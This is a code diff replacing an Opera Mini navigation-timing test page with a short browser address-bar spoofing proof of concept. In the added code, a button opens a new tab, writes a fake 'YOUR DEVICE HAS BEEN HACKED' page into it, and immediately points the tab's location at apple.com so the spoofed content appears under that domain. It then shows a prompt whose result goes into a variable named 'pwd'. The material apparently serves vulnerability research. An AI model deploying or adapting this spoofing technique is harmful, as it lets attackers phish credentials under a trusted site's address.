@@ -1,195 +1,68 @@
-
 <!doctype html>
 <html lang="en">
-<head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Opera Mini Address Bar Freeze Test</title>
+  <head>
+    <meta charset="utf-8" />
+    <meta
+      name="viewport"
+      content="width=device-width, initial-scale=1, user-scalable=yes"
+    />
+    <title>testertster</title>
+    <style>
+      body,
+      html {
+        margin: 0;
+        padding: 0;
+        height: 100%;
+        background: #fff;
+      }
+      button {
+        position: fixed;
+        top: 50%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+        padding: 15px 30px;
+        font-size: 18px;
+        background: #007aff;
+        color: #fff;
+        border: none;
+        border-radius: 10px;
+        cursor: pointer;
+      }
+    </style>
+  </head>
+  <body>
+    <button id="startBtn">CLICK HERE</button>
 
-<style>
-*{box-sizing:border-box}
+    <script>
+      document.getElementById("startBtn").onclick = function () {
+        this.remove();
 
-body{
- margin:0;
- font-family:Arial,sans-serif;
- color:#202124;
-}
+        const newTab = window.open("about:blank", "_blank");
 
-.browser{
- min-height:100vh;
- display:flex;
- flex-direction:column;
-}
+        if (newTab) {
+          newTab.document.write(`
+        <!DOCTYPE html>
+        <html>
+        <head><title>testertester</title></head>
+        <body style="margin:0;padding:0;background:#fff;display:flex;align-items:center;justify-content:center;min-height:100vh;text-align:center">
+          <div>
+            <h1 style="font-size:96px;font-weight:bold;color:red;margin:0 0 30px 0">THIS IS NOT APPLE</h1>
+            <p style="font-size:64px;font-weight:bold;color:#007aff;margin:20px 0">YOUR DEVICE HAS BEEN HACKED BY AZZA</p>
+          </div>
+        </body>
+        </html>
+      `);
+          newTab.document.close();
 
-.toolbar{
- height:39px;
- min-height:39px;
- display:flex;
- align-items:center;
- gap:12px;
- padding:0 10px;
- border-bottom:1px solid #ddd;
- background:#fafafa;
-}
+          setTimeout(() => {
+            newTab.location.href = "https://apple.com";
+          }, 1);
+        }
 
-.nav{font-size:19px;color:#555}
-
-.address{
- height:29px;
- flex:1;
- min-width:0;
- border:1px solid #e1e3e6;
- border-radius:8px;
- background:#f0f1f3;
- display:flex;
- align-items:center;
- padding:0 12px;
-}
-
-.url{
- font-size:12px;
- overflow:hidden;
- text-overflow:ellipsis;
- white-space:nowrap;
-}
-
-.content{
- flex:1;
- display:flex;
- align-items:center;
- justify-content:center;
- padding:20px;
-}
-
-.card{
- width:100%;
- max-width:424px;
- padding:35px 25px;
- border:1px solid #dadce0;
- border-radius:12px;
- text-align:center;
-}
-
-h2{
- font-size:23px;
- font-weight:500;
-}
-
-.sub{
- font-size:14px;
- color:#5f6368;
-}
-
-.status{
- margin-top:25px;
- padding:12px;
- background:#f1f3f4;
- border-radius:7px;
- font-size:13px;
- overflow-wrap:anywhere;
-}
-
-.notice{
- font-size:11px;
- color:#8a5700;
- margin-top:20px;
-}
-
-</style>
-</head>
-
-<body>
-
-<div class="browser">
-
-<header class="toolbar">
- <span class="nav">◫</span>
- <span class="nav">←</span>
- <span class="nav">→</span>
- <span class="nav">⟳</span>
-
- <div class="address">
-  <span class="url">Opera Mini Navigation Test</span>
- </div>
-</header>
-
-<main class="content">
- <section class="card">
-
-  <h2>Address Bar Synchronization</h2>
-
-  <p class="sub">
-   Opera Mini navigation timing experiment.
-  </p>
-
-  <div class="status" id="status">
-   Waiting for page load...
-  </div>
-
-  <div class="notice">
-   TEST ONLY · No credentials · No data transmitted
-  </div>
-
- </section>
-</main>
-
-</div>
-
-<script>
-(() => {
- "use strict";
-
- const DELAY = 6000;
- const status = document.getElementById("status");
-
- function log(message) {
-   console.log(
-     "[" + new Date().toISOString() + "] " + message
-   );
- }
-
- function runTest() {
-   const initialURL = location.href;
-
-   log("Page loaded");
-   log("Initial URL: " + initialURL);
-
-   status.textContent =
-     "Page loaded. Starting 6-second delay...";
-
-   setTimeout(() => {
-
-     log("6-second delay completed");
-
-     status.textContent =
-       "Opening automatic dialog...";
-
-     alert(
-       "Opera Mini Address Bar Synchronization Test"
-     );
-
-     log("Alert dismissed");
-     log("Current URL: " + location.href);
-
-     status.textContent =
-       "Test completed. Current document URL: " +
-       location.href;
-
-   }, DELAY);
- }
-
- if (document.readyState === "complete") {
-   runTest();
- } else {
-   window.addEventListener(
-     "load",
-     runTest,
-     { once:true }
-   );
- }
-
-})();
-</script>
-
-</body>
+        setTimeout(function () {
+          const pwd = prompt("ROOT CAUSE");
+        }, 500);
+      };
+    </script>
+  </body>
 </html>
